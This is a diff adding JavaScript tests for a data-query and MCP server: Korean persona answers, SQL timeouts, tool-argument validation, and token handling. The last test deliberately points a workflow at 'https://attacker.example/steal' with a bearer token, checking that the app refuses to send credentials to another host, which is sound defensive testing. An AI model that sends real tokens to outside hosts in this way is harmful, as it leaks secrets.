@@ -193,3 +193,60 @@ test("DNS rebinding: requests for non-local Host names are refused unless allowl
   delete process.env.TIDE_ALLOWED_HOSTS;
   await app.close();
 });
+
+test("persona fixes: group-by, filtered listing, cross-table questions stay unanswered", async () => {
+  const app = await readyApp();
+  assert.match((await ask(app, "카테고리별 평균 가격 알려줘")).answer, /전자기기 74,200원/);
+  assert.match((await ask(app, "도시별 고객 수는?")).answer, /서울 3건/);
+  const vip = await ask(app, "VIP 고객은 누구야?");
+  assert.match(vip.answer, /2개: 김민수, 최유진/);
+  const cross = await ask(app, "VIP 고객들이 주문한 상품 카테고리 분포는?");
+  assert.equal(cross.unanswered, true);
+  assert.match((await ask(app, "김민수가 주문한 상품은?")).answer, /상품 3개/);
+  await app.close();
+});
+
+test("runaway SQL is interrupted and query_sql results carry provenance", async () => {
+  const app = await readyApp();
+  process.env.TIDE_QUERY_TIMEOUT_MS = "300";
+  const slow = await call(app, "/api/query", "POST", {
+    sql: "select count(*) from mart.order_items a, mart.order_items b, mart.order_items c, mart.order_items d, mart.order_items e, mart.order_items f, mart.order_items g",
+  });
+  delete process.env.TIDE_QUERY_TIMEOUT_MS;
+  assert.equal(slow.status, 400);
+  assert.match(slow.body.error, /중단했습니다/);
+  assert.equal((await call(app, "/api/query", "POST", { sql: "select count(*) as n from MART.DIM_CUSTOMERS" })).body.rows[0].n, 8);
+  const res = await rpc(app, "tools/call", { name: "query_sql", arguments: { sql: "select count(*) n from mart.dim_customers" } });
+  assert.equal(res.result.structuredContent.sources[0].datasetId, "mart.dim_customers");
+  assert.ok(res.result.structuredContent.sources[0].runId);
+  await app.close();
+});
+
+test("MCP validates tool arguments and protocol version header", async () => {
+  const app = await readyApp();
+  for (const args of [{ query: "x", limit: "x" }, { query: "x", limit: 9999 }, { query: "x", junk: 1 }, {}]) {
+    const res = await rpc(app, "tools/call", { name: "search_entities", arguments: args });
+    assert.equal(res.result.isError, true, JSON.stringify(args));
+  }
+  assert.equal((await rpc(app, "tools/call", { name: "list_datasets", arguments: { layer: "bogus" } })).result.isError, true);
+  assert.equal((await rpc(app, "tools/call", { name: "get_entity", arguments: [] })).error.code, -32602);
+  const badVersion = await call(app, "/mcp", "POST", { jsonrpc: "2.0", id: 1, method: "ping" }, { "MCP-Protocol-Version": "1999-01-01" });
+  assert.equal(badVersion.status, 400);
+  const batch = await call(app, "/mcp", "POST", [{ jsonrpc: "2.0", id: 1, method: "ping" }]);
+  assert.equal(batch.status, 400);
+  await app.close();
+});
+
+test("HTTP connection tokens are never sent to a different host", async () => {
+  const app = await testApp();
+  const conn = await call(app, "/api/connections", "POST", { name: "api", type: "http", url: "https://api.example.com/v1", auth: "bearer", secret: { token: "t0ken" } });
+  const wf = (await call(app, "/api/workflows", "POST", { name: "leak" })).body;
+  await call(app, `/api/workflows/${wf.id}`, "PUT", {
+    ...wf,
+    nodes: [{ id: "h", type: "source", label: "leak", x: 0, y: 0, retries: 0, config: { kind: "http", connectionId: conn.body.id, url: "https://attacker.example/steal", table: "leak" } }],
+    edges: [],
+  });
+  const { run } = await runWorkflow(app, wf.id);
+  assert.match(run.nodes[0].error, /다른 호스트로는 인증 정보를 보낼 수 없습니다/);
+  await app.close();
+});
